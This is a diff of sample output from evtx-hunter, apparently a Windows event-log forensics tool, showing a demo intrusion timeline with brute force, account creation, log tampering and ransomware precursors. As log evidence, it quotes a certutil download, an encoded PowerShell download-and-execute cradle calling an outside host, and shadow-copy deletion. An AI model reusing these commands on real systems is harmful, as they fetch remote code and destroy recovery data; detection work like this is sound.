@@ -15,42 +15,42 @@
 ```text
 $ evtx-hunter examples/demo
 
- evtx-hunter v0.3.0  ·  3 log(s)  ·  50 events  ·  2026-10-30 → 2026-10-30  ·  0.0s
+ evtx-hunter v0.3.1  ·  3 log(s)  ·  50 events  ·  2026-10-30 → 2026-10-30  ·  0.0s
 
  LOGS
-   PowerShell-Operational.evtx         2 events  ✔ intact
-   Security.evtx                      45 events  ✖ 2 hidden records recovered, 1 record missing
-   System.evtx                         3 events  ✔ intact
+   PowerShell-Operational.evtx         2 events  intact
+   Security.evtx                      45 events  2 hidden records recovered, 1 record missing
+   System.evtx                         3 events  intact
 
  FINDINGS  (UTC timeline)
-  2026-10-30 21:02:00  ✖ HIGH     Brute-force logon attempts                                 ×37  T1110.001  WS01.corp.example
-                                  └ 37 failed logons for 'administrator' from 203.0.113.50 in 3m 36s (logon type 10)  (until 2026-10-30 21:05:36)
-  2026-10-30 21:05:51  ✖ CRITICAL Brute force succeeded                                       T1110  WS01.corp.example
-                                  └ 37 failed logons for 'administrator' from 203.0.113.50 in 3m 36s (logon type 10), then a successful logon for 'administrator' (type 10) at 21:05:51
-  2026-10-30 21:05:51  ✖ HIGH     Event records missing from the middle of the log            T1070  Security.evtx
-                                  └ 1 record removed: ids 143
-  2026-10-30 21:05:51  • LOW      Remote Desktop logon                                        T1021.001  WS01.corp.example
-                                  └ TargetUserName=administrator · TargetDomainName=WS01 · IpAddress=203.0.113.50
-  2026-10-30 21:08:30  ✖ CRITICAL Records hidden inside other records (log tampering), recovered  T1070  Security.evtx
-                                  └ 2 records invisible to Windows recovered from slack space: ids 144, 148; their findings are marked '(recovered)'
-  2026-10-30 21:08:30  ✖ HIGH     certutil used to download or decode a file                  T1105 T1140  WS01.corp.example  [recovered: hidden from Windows]
-                                  └ CommandLine=certutil.exe -urlcache -split -f http://203.0.113.50/t.exe C:\Users\Public\t.exe · SubjectUserName=administrator
-  2026-10-30 21:09:05  ⚠ MEDIUM   Local or domain user account created                        T1136.001  WS01.corp.example
-                                  └ TargetUserName=support · TargetDomainName=WS01 · SubjectUserName=administrator
-  2026-10-30 21:09:40  ✖ CRITICAL New account added straight to a privileged group            T1136.001 T1098  WS01.corp.example
-                                  └ 'support' created by 'administrator', then added to 'Administrators' 35s later
-  2026-10-30 21:09:40  ✖ HIGH     Account added to a privileged group                         T1098  WS01.corp.example
-                                  └ MemberName=- · MemberSid=S-1-5-21-1004336348-1177238915-682003330-1107 · TargetUserName=Administrators · SubjectUserName=administrator
-  2026-10-30 21:11:02  ✖ HIGH     Service installed with a suspicious command                 T1543.003 T1569.002  WS01.corp.example
-                                  └ ServiceName=WinSysUpd · ImagePath=%COMSPEC% /c powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAa... · AccountName=LocalSystem · decoded=IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/stage2.ps1')
-  2026-10-30 21:12:30  ⚠ MEDIUM   PowerShell started with an encoded command                  T1059.001 T1027  WS01.corp.example
-                                  └ CommandLine=powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKA... · SubjectUserName=administrator · decoded=IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/stage2.ps1')
-  2026-10-30 21:12:40  ✖ HIGH     PowerShell downloads code and executes it in memory         T1059.001 T1105  WS01.corp.example
-                                  └ ScriptBlockText=IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/stage2.ps1')
-  2026-10-30 21:15:00  ✖ CRITICAL Shadow copies or recovery deleted (ransomware precursor)    T1490  WS01.corp.example  [recovered: hidden from Windows]
-                                  └ CommandLine=vssadmin.exe delete shadows /all /quiet · SubjectUserName=administrator
-  2026-10-30 21:16:20  ✖ HIGH     Event log cleared                                           T1070.001  WS01.corp.example
-                                  └ SubjectUserName=administrator · Channel=Windows PowerShell
+  2026-10-30 21:02:00  HIGH     Brute-force logon attempts                                 ×37  T1110.001  WS01.corp.example
+                                └ 37 failed logons for 'administrator' from 203.0.113.50 in 3m 36s (logon type 10)  (until 2026-10-30 21:05:36)
+  2026-10-30 21:05:51  CRITICAL Brute force succeeded                                       T1110  WS01.corp.example
+                                └ 37 failed logons for 'administrator' from 203.0.113.50 in 3m 36s (logon type 10), then a successful logon for 'administrator' (type 10) at 21:05:51
+  2026-10-30 21:05:51  HIGH     Event records missing from the middle of the log            T1070  Security.evtx
+                                └ 1 record removed: ids 143
+  2026-10-30 21:05:51  LOW      Remote Desktop logon                                        T1021.001  WS01.corp.example
+                                └ TargetUserName=administrator · TargetDomainName=WS01 · IpAddress=203.0.113.50
+  2026-10-30 21:08:30  CRITICAL Records hidden inside other records (log tampering), recovered  T1070  Security.evtx
+                                └ 2 records invisible to Windows recovered from slack space: ids 144, 148; their findings are marked '(recovered)'
+  2026-10-30 21:08:30  HIGH     certutil used to download or decode a file                  T1105 T1140  WS01.corp.example  [recovered: hidden from Windows]
+                                └ CommandLine=certutil.exe -urlcache -split -f http://203.0.113.50/t.exe C:\Users\Public\t.exe · SubjectUserName=administrator
+  2026-10-30 21:09:05  MEDIUM   Local or domain user account created                        T1136.001  WS01.corp.example
+                                └ TargetUserName=support · TargetDomainName=WS01 · SubjectUserName=administrator
+  2026-10-30 21:09:40  CRITICAL New account added straight to a privileged group            T1136.001 T1098  WS01.corp.example
+                                └ 'support' created by 'administrator', then added to 'Administrators' 35s later
+  2026-10-30 21:09:40  HIGH     Account added to a privileged group                         T1098  WS01.corp.example
+                                └ MemberName=- · MemberSid=S-1-5-21-1004336348-1177238915-682003330-1107 · TargetUserName=Administrators · SubjectUserName=administrator
+  2026-10-30 21:11:02  HIGH     Service installed with a suspicious command                 T1543.003 T1569.002  WS01.corp.example
+                                └ ServiceName=WinSysUpd · ImagePath=%COMSPEC% /c powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAa... · AccountName=LocalSystem · decoded=IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/stage2.ps1')
+  2026-10-30 21:12:30  MEDIUM   PowerShell started with an encoded command                  T1059.001 T1027  WS01.corp.example
+                                └ CommandLine=powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKA... · SubjectUserName=administrator · decoded=IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/stage2.ps1')
+  2026-10-30 21:12:40  HIGH     PowerShell downloads code and executes it in memory         T1059.001 T1105  WS01.corp.example
+                                └ ScriptBlockText=IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/stage2.ps1')
+  2026-10-30 21:15:00  CRITICAL Shadow copies or recovery deleted (ransomware precursor)    T1490  WS01.corp.example  [recovered: hidden from Windows]
+                                └ CommandLine=vssadmin.exe delete shadows /all /quiet · SubjectUserName=administrator
+  2026-10-30 21:16:20  HIGH     Event log cleared                                           T1070.001  WS01.corp.example
+                                └ SubjectUserName=administrator · Channel=Windows PowerShell
 
  4 critical  ·  7 high  ·  2 medium  ·  1 low  ·  ATT&CK: T1021.001 T1027 T1059.001 T1070 T1070.001 T1098 T1105 T1110 T1110.001 T1136.001 T1140 T1490 T1543.003 T1569.002
 ```
